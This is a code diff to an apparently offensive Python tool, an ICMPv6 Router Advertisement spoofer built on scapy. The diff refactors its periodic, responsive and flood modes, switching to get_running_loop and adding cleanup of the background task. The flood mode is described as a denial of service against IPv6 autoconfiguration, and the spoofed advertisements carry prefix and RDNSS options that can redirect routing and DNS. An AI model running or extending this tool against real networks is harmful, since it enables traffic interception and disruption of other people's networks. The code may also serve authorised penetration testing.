@@ -16,8 +16,7 @@ from __future__ import annotations
 
 import asyncio
 import random
-import time
-from typing import Optional, TYPE_CHECKING
+from typing import TYPE_CHECKING, Optional
 
 from rich.console import Console
 
@@ -95,7 +94,7 @@ class ICMPv6RASpoofер:
     # ── Periodic mode ──────────────────────────────────────────────────────
 
     async def _run_periodic(self, iface: str) -> None:
-        loop = asyncio.get_event_loop()
+        loop = asyncio.get_running_loop()
         sent = 0
         console.print("  [green]✓ Sending periodic Router Advertisements[/green]")
 
@@ -119,7 +118,7 @@ class ICMPv6RASpoofер:
 
     async def _run_responsive(self, iface: str) -> None:
         """Sniff RS frames and respond immediately + send periodic background RAs."""
-        self._loop = asyncio.get_event_loop()
+        self._loop = asyncio.get_running_loop()
         try:
             from scapy.all import AsyncSniffer
             sniffer = AsyncSniffer(
@@ -132,19 +131,27 @@ class ICMPv6RASpoofер:
             console.print("  [green]✓ Responsive mode: listening for Router Solicitations[/green]")
 
             background = asyncio.ensure_future(self._run_periodic(iface))
-            while not self._stop_event.is_set():
+            try:
+                while not self._stop_event.is_set():
+                    try:
+                        (client_ipv6, src_mac) = await asyncio.wait_for(
+                            self._packet_queue.get(), timeout=0.5
+                        )
+                        loop = asyncio.get_running_loop()
+                        await loop.run_in_executor(
+                            None, self._send_ra, iface, client_ipv6
+                        )
+                        console.print(
+                            f"  [cyan][RA][/cyan] Solicitation from {client_ipv6} — responded"
+                        )
+                    except asyncio.TimeoutError:
+                        pass
+            finally:
+                # Stop the periodic RA task so it can't outlive responsive mode.
+                background.cancel()
                 try:
-                    (client_ipv6, src_mac) = await asyncio.wait_for(
-                        self._packet_queue.get(), timeout=0.5
-                    )
-                    loop = asyncio.get_event_loop()
-                    await loop.run_in_executor(
-                        None, self._send_ra, iface, client_ipv6
-                    )
-                    console.print(
-                        f"  [cyan][RA][/cyan] Solicitation from {client_ipv6} — responded"
-                    )
-                except asyncio.TimeoutError:
+                    await background
+                except (asyncio.CancelledError, Exception):
                     pass
         finally:
             try:
@@ -171,7 +178,7 @@ class ICMPv6RASpoofер:
 
     async def _run_flood(self, iface: str) -> None:
         """Rapid RA flood — DoS for IPv6 autoconfiguration."""
-        loop = asyncio.get_event_loop()
+        loop = asyncio.get_running_loop()
         console.print("  [bold red]⚠ RA Flood mode — this will disrupt IPv6 routing[/bold red]")
         sent = 0
         while not self._stop_event.is_set():
@@ -188,8 +195,14 @@ class ICMPv6RASpoofер:
         """Build and send a Router Advertisement (executor thread)."""
         try:
             from scapy.all import (
-                Ether, IPv6, ICMPv6ND_RA, ICMPv6NDOptPrefixInfo,
-                ICMPv6NDOptSrcLLAddr, ICMPv6NDOptRDNSS, sendp, get_if_hwaddr
+                Ether,
+                ICMPv6ND_RA,
+                ICMPv6NDOptPrefixInfo,
+                ICMPv6NDOptRDNSS,
+                ICMPv6NDOptSrcLLAddr,
+                IPv6,
+                get_if_hwaddr,
+                sendp,
             )
 
             prefix_addr, prefix_len = self.prefix.split("/")
